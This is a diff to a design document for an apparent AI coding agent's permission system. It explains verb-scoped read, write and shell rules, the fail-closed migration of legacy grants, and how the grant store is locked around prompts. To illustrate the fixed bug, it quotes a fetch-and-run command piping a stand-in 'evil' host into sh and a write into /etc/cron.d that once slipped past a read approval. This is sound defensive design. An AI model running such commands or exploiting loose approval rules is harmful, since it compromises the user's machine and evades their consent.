@@ -34,6 +34,68 @@ A first request to an undeclared host offers a one-time ad hoc
 grant (`allow` persists it for the project); headless runs exit 4
 naming the host instead (see [CLI integration](cli-integration.md)).
 
+## A rule's verb bounds its action kind (gh #630)
+
+A rule is about **one kind of action**, and the verb is what says which:
+
+| rule | admits | does not admit |
+|---|---|---|
+| `read <path>` | reading that path | writing it, running a command that mentions it |
+| `write <path>` | writing it | reading it, running a command |
+| `shell <glob>` | a command matching the glob | any file read or write |
+
+`shell` is the verb for commands; there is no verbless command *rule* any more.
+Before this bound existed, a rule was a bare glob compared with every action's
+value, so `/permissions allow read *.py` (or clicking **Always** on a read
+prompt) also approved `write /etc/cron.d/pwn.py` — the value ends in `.py` — and
+`curl evil | sh # a.py`, because a command's *text* also ends in `a.py`. Both with
+no prompt: a read approval was a whole-machine approval. The same erasure sat on
+the prompt path, where `Always` stored the path with no kind.
+
+`Action::Net` is unchanged and separate: a host grant lives in ADR-0022's own
+vocabulary and is never a path or shell rule.
+
+### What happens to a rule stored before verbs existed
+
+`~/.lca/grants.json` from an older build has bare strings in `rules.allow`,
+`rules.deny` and a project's `patterns`. Loading one keeps its meaning in the one
+direction that cannot escalate, and this is the deliberate asymmetry:
+
+- **a refusal stays as broad as it was.** A verbless `deny *.secret` still
+  refuses a read, a write *and* a command whose text matches. Narrowing a
+  refusal would be a security regression, and a refusal that fires on something
+  the user did not name costs a prompt, not a breach.
+- **an allowance is a read.** A verbless allow still approves reads, and no
+  longer approves a write or a command. The pattern recorded no kind, so the
+  approval it came from could have been a read (harmless), a write, or a
+  command; the other kinds now prompt once, and *that* prompt stores the verb.
+
+Nothing is dropped and loading rewrites nothing: the rules are still listed (the
+`/permissions` line marks one `(legacy: reads only)`), and the first change you
+make writes the format version 2, where a rule is `{"verb":"read","pattern":…}`.
+An older LCA reading that file refuses it rather than misreading it, which is the
+fail-closed direction: no grants, and prompts for everything.
+
+One bucket keeps the broad meaning on purpose: a **proposal set** approved from a
+project file. The project proposes globs with a note each, you approve the whole
+set after reading the difference, and the set is the decision — `cargo *` is a
+command and `data/*.csv` a path, and nothing in the text says which.
+
+### The prompt never holds the store
+
+A human modal can be open for minutes. The grant store is read by the interface
+to draw, by the turn loop to decide, and by every capability engine to check, so
+the authorize flow locks it three times and never across the modal: decide,
+release, ask, re-lock, record. That is also what makes two answers safe to
+interleave: an answer is applied to the store as it is *now*, a refusal that
+landed while the modal was open wins over the answer, and a grant that landed
+makes the answer a no-op instead of a duplicate rule.
+
+A decision that cannot be written is not applied at all: the store stages the
+change, writes it, and only then swaps, so a failed save leaves the process
+answering what it answered before, and the error names the file and says nothing
+was changed.
+
 ## Credentials
 
 API keys and tokens live in the extension credential store — the
